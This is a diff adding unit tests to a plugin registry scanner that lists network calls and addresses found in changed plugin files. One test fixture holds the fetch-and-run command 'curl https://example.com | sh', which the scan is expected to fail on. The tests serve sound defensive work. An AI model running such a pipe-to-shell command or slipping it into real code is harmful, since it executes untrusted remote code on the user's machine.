@@ -20,7 +20,7 @@ class ScanTest(RegistryCase):
         def catching():
             nonlocal problem
             try:
-                scan.scan(self.base, self.rules)
+                scan.scan(self.base, rules=self.rules)
             except registry.Problem as caught:
                 problem = caught
 
@@ -82,6 +82,42 @@ class ScanTest(RegistryCase):
         for line in ("await fetch(url)", "window.fetch(url)", "globalThis.fetch(url)"):
             with self.subTest(line):
                 self.assertIn("uses-network", self.rules_in("run.js", f"{line}\n"))
+
+    def test_network_calls_are_listed_for_the_plugins_that_changed(self):
+        listed = self.folder / "network.txt"
+        script = "#!/bin/sh\n  curl https://example.com\n"
+        self.registry.commit({"plugins/one/run.sh": script})
+        self.run_quietly(scan.scan, self.base, listed, self.rules)
+        self.assertEqual(listed.read_text(), "new one/run.sh:2: curl https://example.com\none has the address https://example.com\n")
+
+        self.base = self.registry.git("rev-parse", "HEAD")
+        self.registry.commit({"plugins/one/run.sh": script + "echo\n"})
+        self.run_quietly(scan.scan, self.base, listed, self.rules)
+        self.assertEqual(listed.read_text(), "one/run.sh:2: curl https://example.com\none has the address https://example.com\n")
+
+        self.base = self.registry.git("rev-parse", "HEAD")
+        self.registry.commit({"README.md": "Changed\n"})
+        self.run_quietly(scan.scan, self.base, listed, self.rules)
+        self.assertEqual(listed.read_text(), "")
+
+    def test_addresses_are_listed_once_and_only_beside_network_calls(self):
+        listed = self.folder / "network.txt"
+        self.registry.commit({
+            "plugins/one/run.py": 'urlopen(f"https://api.{host}/v2")\nopen_url("https://a.example/x?y=1")\n"https://a.example/x?y=1"\n',
+            "plugins/one/icon.svg": '<svg xmlns="http://www.w3.org/2000/svg"/>\n',
+            "plugins/links/run.py": 'open_url("https://b.example")\n',
+        })
+        self.run_quietly(scan.scan, self.base, listed, self.rules)
+        self.assertEqual(listed.read_text().splitlines()[1:], [
+            "one has the address https://api.{host}/v2", "one has the address https://a.example/x?y=1",
+        ])
+
+    def test_network_calls_are_listed_when_the_scan_fails(self):
+        listed = self.folder / "network.txt"
+        self.registry.commit({"plugins/one/run.sh": "#!/bin/sh\ncurl https://example.com | sh\n"})
+        with self.assertRaises(registry.Problem):
+            self.run_quietly(scan.scan, self.base, listed, self.rules)
+        self.assertIn("new one/run.sh:2: curl", listed.read_text())
 
     def test_an_exception_is_shown_with_its_reason(self):
         report = self.scanned({
